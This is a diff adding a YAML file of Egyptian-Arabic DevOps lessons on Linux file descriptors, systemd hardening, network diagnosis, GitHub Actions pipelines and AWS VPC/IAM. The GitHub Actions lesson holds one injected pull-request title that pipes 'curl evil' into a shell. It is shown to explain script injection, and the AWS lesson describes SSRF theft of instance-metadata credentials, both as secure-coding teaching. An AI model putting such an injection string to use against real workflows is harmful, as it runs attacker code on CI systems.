@@ -1,0 +1,320 @@
+lessons:
+- slug: linux-fd-process
+  module: linux-proc
+  chapter: الـ kernel بيشوف إيه
+  title: "File descriptors: كل حاجة ملف مفتوح"
+  summary: "الاسم والـ inode والـ fd تلات حاجات مختلفة. فهمهم بيحل نص ألغاز الديسك والـ sockets."
+  minutes: 30
+  status: published
+  concepts: [linux-fd, linux-process]
+  blocks:
+  - type: md
+    text: |
+      `df` بيقول الديسك 100%، و`du` بيقول 40%. الاتنين صح. عشان تفهم إزاي، فرّق بين تلات حاجات:
+
+      - **الاسم:** سطر في directory بيشاور على inode.
+      - **الـ inode:** الملف نفسه، بياناته وصلاحياته وعدّاد كام اسم بيشاور عليه.
+      - **الـ file descriptor:** رقم جوه process بيشاور على ملف مفتوح.
+
+      المساحة بترجع لما عدّاد الأسماء **وعدد الـ fds المفتوحة** يوصلوا لصفر.
+  - type: diagram
+    title: إيه اللي بيحصل بعد rm وملف مفتوح
+    width: 700
+    height: 240
+    nodes:
+    - {id: dir, label: directory, sub: app.log → 7741, x: 20, y: 30, w: 170, detail: "الـ `rm` بيمسح السطر ده بس. عشان كده الصلاحية المطلوبة للمسح هي write على الـ directory، مش على الملف."}
+    - {id: p, label: process, sub: fd 3, x: 20, y: 160, w: 170, kind: actor, detail: "فتحت الملف قبل المسح، ولسه بتكتب فيه عادي."}
+    - {id: i, label: inode 7741, sub: links وopen count, x: 270, y: 95, w: 170, kind: store, detail: "طول ما فيه link أو fd مفتوح، الـ kernel مش هيحرره."}
+    - {id: b, label: blocks, sub: 38GB, x: 520, y: 95, w: 150, kind: store, detail: "`df` بيعد دي. `du` بيمشي على الأسماء، فمش بيشوفها."}
+    edges: [{a: dir, b: i, label: link}, {a: p, b: i, label: open}, {a: i, b: b}]
+    frames:
+    - {text: "الوضع العادي: اسم وfd على نفس الـ inode.", nodes: [dir, p, i, b], edges: [0, 1, 2]}
+    - {text: "بعد `rm`: الاسم راح، والـ fd لسه ماسك الـ inode والمساحة.", nodes: [p, i, b], edges: [1, 2]}
+  - type: terminal
+    title: لاقي الملف الممسوح
+    steps:
+    - {cmd: "sudo lsof +L1", out: "COMMAND  PID USER  FD  TYPE  SIZE/OFF NLINK NAME\njava    2214 app   7w  REG 40802189312    0 /var/log/app.log (deleted)", why: "`+L1` بيعرض الملفات المفتوحة اللي عدد أسمائها أقل من 1."}
+    - {cmd: "sudo ls -l /proc/2214/fd/7", out: "/proc/2214/fd/7 -> /var/log/app.log (deleted)", why: "من غير lsof. الـ `/proc` موجود على أي Linux."}
+    - {cmd: "sudo truncate -s 0 /proc/2214/fd/7", guess: "المساحة هترجع من غير restart؟", out: "", why: "أيوه. المسار ده بيفتح نفس الـ inode، والـ truncate بيحرر الـ blocks والـ process شغالة."}
+  - type: table
+    title: حالات الـ process في ps
+    head: [الحالة, معناها, kill -9 ينفع؟]
+    rows:
+    - [R, شغالة أو مستنية CPU, أيوه]
+    - [S, نايمة مستنية حدث, أيوه]
+    - [D, مستنية I/O في الـ kernel, "غالبًا لأ لحد ما الـ I/O يخلص. ابحث عن disk أو NFS واقع"]
+    - [Z, "ماتت، والأب لسه مقراش الـ exit code", "لأ، هي ميتة أصلًا. المشكلة في الأب"]
+  - type: callout
+    tone: security
+    title: نفس المعلومة من ناحية المهاجم
+    text: "malware كتير بيمسح الـ binary بتاعه بعد ما يشتغل. `ls -l /proc/*/exe 2>/dev/null | grep deleted` بيكشفه، وتقدر تنسخ نسخة منه للتحليل من `/proc/<PID>/exe`. وفيه حالة بريئة: تحديث package والـ service لسه شغالة بالنسخة القديمة."
+  - type: challenge
+    title: "تحدي: Too many open files"
+    text: "service بتقع بـ `EMFILE`. اكتب الخطوات اللي تفرّق بيها بين حد قليل وfd leak، وأنهي أمر يثبت كل احتمال."
+    hints: ["`/proc/<PID>/limits` فيه الحد، و`ls /proc/<PID>/fd | wc -l` فيه المستخدم. اللي بيفرق هو شكل الرقم مع الوقت."]
+  references:
+  - {title: "man 5 proc_pid_fd", url: https://man7.org/linux/man-pages/man5/proc_pid_fd.5.html}
+  - {title: "man 2 unlink", url: https://man7.org/linux/man-pages/man2/unlink.2.html}
+- slug: linux-permissions-systemd
+  module: linux-ops
+  chapter: أقل صلاحيات
+  title: شغّل service من غير root
+  summary: "الصلاحيات من وجهة نظر الـ kernel، وبعدها systemd unit متقفّل."
+  minutes: 30
+  status: published
+  concepts: [linux-permissions, linux-process]
+  blocks:
+  - type: md
+    text: |
+      الـ kernel بيفحص صلاحية الملف بترتيب ثابت، و**أول تطابق بينهي الفحص**: لو أنت الـ owner بياخد bits الـ owner بس، حتى لو الـ group عنده أكتر. وقبل الملف نفسه، لازم يكون معاك `x` على **كل** directory في المسار.
+  - type: table
+    title: نفس الحرف، معنيين
+    head: ["", على ملف, على directory]
+    rows:
+    - [r, تقرا المحتوى, تعرض الأسماء]
+    - [w, تعدّل المحتوى, تضيف وتمسح وتغيّر أسماء]
+    - [x, تشغّله, تعدّي منه للي جواه]
+  - type: terminal
+    title: فين الصلاحية الناقصة؟
+    steps:
+    - {cmd: namei -l /srv/app/data/file.csv, out: "drwxr-xr-x root root /\ndrwxr-xr-x root root srv\ndrwxr-x--- app  app  app\ndrwxrwxrwx app  app  data\n-rw-rw-rw- app  app  file.csv", guess: "المستخدم `www-data` مش عارف يقرا الملف مع إنه 666. ليه؟", why: "`/srv/app` صلاحياته 750 والـ others ملهمش `x`. الأمر `namei -l` بيعرض المسار كله، فبيوفر عليك الـ chmod العشوائي."}
+  - type: code
+    lang: ini
+    title: /etc/systemd/system/billing.service
+    code: |
+      [Service]
+      User=billing
+      ExecStart=/opt/billing/bin/server
+      Restart=on-failure
+      RestartSec=2
+      NoNewPrivileges=true
+      ProtectSystem=strict
+      ProtectHome=true
+      PrivateTmp=true
+      StateDirectory=billing
+      CapabilityBoundingSet=
+      MemoryMax=512M
+    notes:
+    - "`User=billing`: حساب نظام من غير shell."
+    - "`Restart=on-failure`: بيرجع لو وقع، ومش لو أنت وقفته."
+    - "`ProtectSystem=strict`: الـ filesystem كله read-only للـ service، ما عدا اللي تسمح بيه."
+    - "`StateDirectory`: بيعمل `/var/lib/billing` بملكية صح، وده المكان الوحيد اللي بتكتب فيه."
+    - "`CapabilityBoundingSet=` فاضي: ولا capability. نفس فكرة `--cap-drop ALL`."
+    - "`MemoryMax`: نفس الـ cgroup اللي هتقابله في Docker."
+  - type: callout
+    tone: production
+    title: قيس التقفيل
+    text: "`systemd-analyze security billing.service` بيدّي درجة تعرّض لكل service ويقول أنهي إعداد ناقص. استخدمه كقائمة مراجعة، ومش كهدف توصل بيه لصفر."
+  - type: challenge
+    title: "تحدي: port 443 من غير root"
+    text: "التطبيق محتاج يسمع على 443 وهو شغال بمستخدم عادي. اذكر طريقتين، وقول أنهي أأمن وليه."
+    hints: ["capability واحدة بس محتاجة: `CAP_NET_BIND_SERVICE`.", "أو خلّي systemd يفتح الـ socket ويسلّمه للتطبيق."]
+  references:
+  - {title: "man 7 path_resolution", url: https://man7.org/linux/man-pages/man7/path_resolution.7.html}
+  - {title: "systemd.exec: Sandboxing", url: https://www.freedesktop.org/software/systemd/man/latest/systemd.exec.html}
+- slug: net-layered-diagnosis
+  module: net-diag
+  chapter: المنهج
+  title: "مش بيتصل: 5 أسئلة بالترتيب"
+  summary: "DNS وrouting وport وTLS وتطبيق. كل خطوة بأمر واحد وبتقفل نص الاحتمالات."
+  minutes: 35
+  status: published
+  concepts: [net-troubleshoot, net-sockets]
+  blocks:
+  - type: md
+    text: |
+      "الموقع مش شغال" ممكن يكون 20 سبب. بدل التخمين، امشي مع الـ request بنفس الترتيب اللي بيمشي بيه، ووقّف عند أول خطوة تفشل. كل اللي بعدها عَرَض.
+  - type: diagram
+    title: كل خطوة وفشلها
+    width: 760
+    height: 230
+    nodes:
+    - {id: a, label: DNS, sub: اسم → IP, x: 15, y: 40, w: 120, detail: "الفشل: `Could not resolve host`. الأداة: `dig +short name`، و`getent hosts name` عشان تشوف اللي التطبيق شايفه فعلًا."}
+    - {id: b, label: Route, sub: packet بيوصل؟, x: 165, y: 40, w: 125, detail: "الفشل: `No route to host` أو timeout. الأداة: `ip route get <IP>`."}
+    - {id: c, label: TCP, sub: port مفتوح؟, x: 320, y: 40, w: 125, detail: "الفشل: refused أو timeout. الأداة: `nc -vz -w3 host 443`."}
+    - {id: d, label: TLS, sub: الشهادة, x: 475, y: 40, w: 120, detail: "الفشل: certificate error. الأداة: `openssl s_client -connect host:443 -servername host`."}
+    - {id: e, label: HTTP, sub: التطبيق, x: 625, y: 40, w: 120, kind: store, detail: "الفشل: 502 أو 504. الشبكة سليمة والمشكلة بين الـ proxy والتطبيق."}
+    - {id: r, label: RST, sub: refused, x: 250, y: 150, w: 120, kind: boundary, detail: "رد فوري: الجهاز موجود، ومفيش process سامعة على الـ address والـ port ده."}
+    - {id: t, label: صمت, sub: timeout, x: 400, y: 150, w: 120, kind: boundary, detail: "الـ packet اتـ DROP في firewall أو security group، أو الجهاز مش موجود."}
+    edges: [{a: a, b: b}, {a: b, b: c}, {a: c, b: d}, {a: d, b: e}, {a: c, b: r, dashed: true}, {a: c, b: t, dashed: true}]
+    frames:
+    - {text: "الاسم بيترجم؟", nodes: [a], edges: []}
+    - {text: "فيه طريق للـ IP؟", nodes: [a, b], edges: [0]}
+    - {text: "الـ port بيرد؟ الفرق بين refused وtimeout هو أهم معلومة هنا.", nodes: [c, r, t], edges: [4, 5]}
+    - {text: "بعد كده TLS، وبعده التطبيق.", nodes: [c, d, e], edges: [2, 3]}
+  - type: table
+    title: refused ولا timeout
+    head: ["", Connection refused, Connection timed out]
+    rows:
+    - [اللي حصل في الـ packets, "SYN راح، ورجع RST", SYN راح ومحدش رد]
+    - [السرعة, فوري, بعد ثواني كتير]
+    - [المعنى الغالب, "الجهاز شغال، والـ service واقفة أو سامعة على عنوان تاني", firewall بيعمل DROP أو security group أو routing]
+    - [أول أمر, "`ss -ltnp` على السيرفر", راجع الـ firewall والـ security group]
+  - type: terminal
+    title: curl بيقسّملك الوقت
+    steps:
+    - {cmd: "curl -so /dev/null -w 'dns=%{time_namelookup} tcp=%{time_connect} tls=%{time_appconnect} first=%{time_starttransfer}\\n' https://example.com", out: "dns=0.004 tcp=0.031 tls=0.078 first=2.914", guess: البطء فين؟, why: "الأرقام تراكمية. لحد الـ TLS 78ms، والباقي 2.8 ثانية مستني أول byte. يبقى التطبيق، مش الشبكة."}
+    - {cmd: ss -ltnp, out: "State  Local Address:Port  Process\nLISTEN 127.0.0.1:8080      users:((\"node\",pid=912))", why: "سامع على loopback بس. من بره هياخد refused مهما فتحت في الـ firewall."}
+  - type: expand
+    title: "ليه ping مش دليل؟"
+    text: "`ping` بيستخدم ICMP، والتطبيق بيستخدم TCP. ممكن الـ ICMP مقفول والموقع شغال، أو الـ ping شغال والـ port مقفول. كمان `ping 8.8.8.8` لو شغال والاسم مش بيترجم، يبقى الـ routing سليم والمشكلة DNS."
+  - type: callout
+    tone: security
+    title: DROP ولا REJECT؟
+    text: "الـ DROP بيبطّأ الـ scanning وبيصعّب التشخيص. منطقي على حدود الإنترنت. جوه شبكتك الداخلية، الـ REJECT بيوفر ساعات من \"هي واقفة ولا مقفولة؟\"."
+  - type: challenge
+    title: "تحدي: اقرا الـ handshake"
+    text: "شغّل `tcpdump` على جهاز تجارب، واعمل اتصال ناجح واتصال refused واتصال timeout. ارسم الـ packets بتاعة كل واحد."
+    hints: ["`sudo tcpdump -ni any 'tcp port 8080'`، ودوّر على الـ flags: `[S]` و`[S.]` و`[R.]`."]
+  references:
+  - {title: "RFC 9293: Transmission Control Protocol", url: https://www.rfc-editor.org/rfc/rfc9293}
+  - {title: "man 8 ss", url: https://man7.org/linux/man-pages/man8/ss.8.html}
+  - {title: "curl man page: --write-out", url: https://curl.se/docs/manpage.html}
+- slug: pipeline-from-commit
+  module: devops-pipe
+  chapter: الفكرة
+  title: "Pipeline: ابني مرة وانقل نفس الـ artifact"
+  summary: "المراحل والـ gates، وليه إعادة الـ build لكل بيئة غلط، وإزاي تقفل الثغرات الشهيرة في GitHub Actions."
+  minutes: 40
+  status: published
+  concepts: [cicd-pipeline, cicd-security]
+  blocks:
+  - type: md
+    text: |
+      النشر اليدوي بيشتغل لحد ما ينسى حد خطوة. الـ pipeline بيحوّل "فاكر تعمل إيه" لكود يتراجع ويتكرر. القاعدة الأهم: **ابني artifact واحد، واختبره، وانقل نفس الـ artifact بين البيئات**. لو بنيت من جديد للـ production، يبقى اللي اختبرته مش هو اللي نشرته.
+  - type: diagram
+    title: من commit لـ production
+    width: 760
+    height: 230
+    nodes:
+    - {id: c, label: commit, x: 10, y: 40, w: 95, kind: actor, detail: "كل اللي بعد كده بيتعرّف بالـ SHA بتاع الـ commit ده."}
+    - {id: t, label: test, sub: unit + lint, x: 135, y: 40, w: 110, detail: "سريع: أقل من 5 دقايق، وإلا الناس هتتخطاه."}
+    - {id: b, label: build, sub: image واحدة, x: 275, y: 40, w: 115, detail: "الـ tag بالـ commit SHA. ومن هنا بنستخدم الـ digest."}
+    - {id: s, label: scan, sub: CVE + secrets, x: 420, y: 40, w: 115, detail: "gate: بيوقف على critical اللي ليها إصلاح. لو وقّف على كل حاجة هيتقفل بعد أسبوع."}
+    - {id: g, label: staging, sub: smoke test, x: 565, y: 40, w: 110, detail: "نفس الـ digest، وconfig مختلفة."}
+    - {id: p, label: production, sub: نفس الـ digest, x: 565, y: 150, w: 110, kind: store, detail: "موافقة بشرية أو canary تلقائي. الـ rollback = الـ digest القديم."}
+    edges: [{a: c, b: t}, {a: t, b: b}, {a: b, b: s}, {a: s, b: g}, {a: g, b: p, label: gate}]
+    frames:
+    - {text: "الأرخص الأول: test بيفشل بدري.", nodes: [c, t], edges: [0]}
+    - {text: build مرة واحدة وفحص للناتج نفسه., nodes: [t, b, s], edges: [1, 2]}
+    - {text: "الترقية بتنقل الـ digest، مش بتبني تاني.", nodes: [s, g, p], edges: [3, 4]}
+  - type: code
+    lang: yaml
+    title: .github/workflows/deploy.yml
+    code: |
+      on:
+        push:
+          branches: [main]
+      permissions:
+        contents: read
+      concurrency:
+        group: deploy
+        cancel-in-progress: false
+      jobs:
+        test:
+          runs-on: ubuntu-latest
+          steps:
+            - uses: actions/checkout@<full-commit-sha>
+            - run: npm ci && npm test
+        deploy:
+          needs: test
+          environment: production
+          permissions:
+            contents: read
+            id-token: write
+          runs-on: ubuntu-latest
+          steps:
+            - run: ./deploy.sh "$GITHUB_SHA"
+    notes:
+    - "`permissions` فوق: الـ token يقرا بس. كل job ياخد الزيادة اللي محتاجها."
+    - "`concurrency`: اتنين deploy ميشتغلوش مع بعض."
+    - "`needs: test`: من غيرها الـ jobs بتشتغل بالتوازي، والـ deploy ممكن يخلص والاختبار فاشل."
+    - "`environment: production`: بيسمحلك تطلب موافقة وتحط أسرار خاصة بالبيئة دي."
+    - "`id-token: write`: عشان OIDC. الـ job بياخد credentials مؤقتة من AWS بدل مفتاح دائم."
+  - type: compare
+    lang: yaml
+    before_title: أي حد يفتح PR ينفذ أوامر
+    after_title: القيمة data مش code
+    before: |
+      - run: echo "PR: ${{ github.event.pull_request.title }}"
+    after: |
+      - env:
+          TITLE: ${{ github.event.pull_request.title }}
+        run: echo "PR: $TITLE"
+    text: "الـ `${{ }}` بيتبدّل نصًا **قبل** ما الـ shell يشتغل. عنوان زي `\"; curl evil | sh; \"` هيبقى جزء من الـ script. مع `env` الـ shell بيستقبله كقيمة."
+  - type: callout
+    tone: security
+    title: تثبيت الـ actions
+    text: "الـ tag زي `v4` ممكن يتحرك لـ commit تاني لو الـ repo اتخترق. توثيق GitHub بيقترح full commit SHA، وبيقول إن الـ workflow dependency lockfiles حماية أقوى لو تقدر تستخدمها."
+  - type: challenge
+    title: "تحدي: ارسم الـ pipeline بتاعك"
+    text: "خد repo من عندك وارسم مراحله الحالية. حدد: فين الـ artifact بيتبني أكتر من مرة؟ وإيه اللي يحصل لو الـ deploy فشل في النص؟"
+    hints: ["دوّر على `docker build` أو `npm run build` بيتكرر على السيرفر نفسه."]
+  references:
+  - {title: "GitHub Docs: Secure use reference", url: https://docs.github.com/en/actions/reference/security/secure-use}
+  - {title: "GitHub Docs: OpenID Connect", url: https://docs.github.com/en/actions/concepts/security/openid-connect}
+- slug: aws-vpc-iam
+  module: aws-net-iam
+  chapter: الأساس
+  title: VPC وIAM قبل أي service
+  summary: "subnet خاصة ليه وإزاي بتطلع للإنترنت، وتطبيق بيقرا من S3 من غير أي access key."
+  minutes: 40
+  status: published
+  concepts: [aws-vpc, aws-iam]
+  blocks:
+  - type: md
+    text: |
+      أي service في AWS بتسأل سؤالين: **مين يقدر يوصلي على الشبكة؟** (VPC) و**مين مسموحله يعمل العملية دي؟** (IAM). الاتنين مستقلين. EC2 في subnet خاصة لسه ممكن تمسح S3 bucket لو الـ role بتاعها واسع.
+  - type: diagram
+    title: subnet عامة وخاصة
+    width: 760
+    height: 330
+    nodes:
+    - {id: net, label: الإنترنت, x: 15, y: 130, w: 110, kind: actor}
+    - {id: igw, label: Internet Gateway, x: 165, y: 130, w: 140, detail: "الـ subnet بتبقى عامة لما الـ route table بتاعها فيه `0.0.0.0/0` على الـ IGW. مفيش checkbox اسمه public."}
+    - {id: alb, label: Load Balancer, sub: public subnet, x: 355, y: 40, w: 150, detail: "المكان الوحيد اللي بيستقبل من الإنترنت."}
+    - {id: natg, label: NAT Gateway, sub: public subnet, x: 355, y: 220, w: 150, detail: "بيسمح للـ private subnet **تبدأ** اتصال لبره. محدش من بره يقدر يبدأ اتصال عن طريقه. ليه تكلفة بالساعة وبالـ GB."}
+    - {id: ec2, label: EC2 app, sub: private subnet, x: 570, y: 40, w: 150, kind: store, detail: "مفيش public IP. الـ security group بيسمح من الـ security group بتاع الـ ALB بس."}
+    - {id: vpce, label: S3 Gateway Endpoint, sub: من غير NAT, x: 570, y: 220, w: 170, detail: "طريق مباشر لـ S3 من جوه الـ VPC. الـ gateway endpoint لـ S3 مفيهوش تكلفة إضافية، وبيوفر مصاريف الـ NAT."}
+    edges: [{a: net, b: igw}, {a: igw, b: alb}, {a: alb, b: ec2, label: SG → SG}, {a: ec2, b: natg, label: updates, dashed: true}, {a: natg, b: igw, dashed: true}, {a: ec2, b: vpce, label: S3, dashed: true}]
+    frames:
+    - {text: "الداخل: الإنترنت بيوصل للـ load balancer بس.", nodes: [net, igw, alb], edges: [0, 1]}
+    - {text: "الـ ALB بيكلم التطبيق في الـ private subnet.", nodes: [alb, ec2], edges: [2]}
+    - {text: "الخارج: التطبيق بينزّل updates عن طريق الـ NAT، والاتجاه واحد.", nodes: [ec2, natg, igw], edges: [3, 4]}
+    - {text: "وS3 ليه طريق خاص من غير إنترنت.", nodes: [ec2, vpce], edges: [5]}
+  - type: compare
+    lang: bash
+    before_title: مفتاح دائم في .env
+    after_title: IAM role على الـ instance
+    before: |
+      AWS_ACCESS_KEY_ID=AKIA...
+      AWS_SECRET_ACCESS_KEY=...
+    after: |
+      # مفيش مفاتيح خالص. الـ SDK بياخد credentials مؤقتة
+      # من الـ instance metadata وبيجددها لوحده.
+      aws sts get-caller-identity
+    text: "المفتاح في `.env` بيشتغل من أي مكان في العالم ومبينتهيش. الـ role credentials مؤقتة، ومربوطة بالـ instance، ومفيش حاجة تتسرب في Git."
+  - type: callout
+    tone: security
+    title: IMDSv2 إجباري
+    text: "لو التطبيق فيه SSRF، المهاجم ممكن يخليه يطلب `http://169.254.169.254` وياخد الـ role credentials. IMDSv2 بيطلب token بـ PUT request الأول، وده بيقفل معظم حالات الـ SSRF البسيطة. اضبط `HttpTokens=required`."
+  - type: table
+    title: إزاي IAM بيقرر
+    head: [الحالة, النتيجة]
+    rows:
+    - [مفيش أي policy ذكرت العملية, مرفوض]
+    - [فيه Allow ومفيش Deny, مسموح]
+    - [فيه Allow وفيه Deny, "**مرفوض**. الـ Deny الصريح بيكسب دايمًا"]
+    - [فيه Allow في الـ policy والـ SCP مش سامح, مرفوض]
+  - type: callout
+    tone: warn
+    title: تكلفة قبل ما تجرّب
+    text: "الـ NAT Gateway والـ Load Balancer بيتحاسبوا بالساعة حتى وهم واقفين من غير traffic. اعمل AWS Budget بتنبيه قبل أي تجربة، واقفل اللي عملته في نفس اليوم."
+  - type: challenge
+    title: "تحدي: من غير SSH"
+    text: "صمّم وصول للـ EC2 الخاصة دي للـ debugging من غير ما تفتح port 22 في أي security group ومن غير bastion."
+    hints: ["SSM Session Manager: الـ agent هو اللي بيبدأ اتصال لبره.", "محتاج IAM role فيها صلاحيات SSM، وطريق لبره أو VPC endpoints."]
+  references:
+  - {title: "AWS: IAM policy evaluation logic", url: https://docs.aws.amazon.com/IAM/latest/UserGuide/reference_policies_evaluation-logic.html}
+  - {title: "AWS: NAT gateways", url: https://docs.aws.amazon.com/vpc/latest/userguide/vpc-nat-gateway.html}
+  - {title: "AWS: Configure the Instance Metadata Service", url: https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/configuring-instance-metadata-service.html}
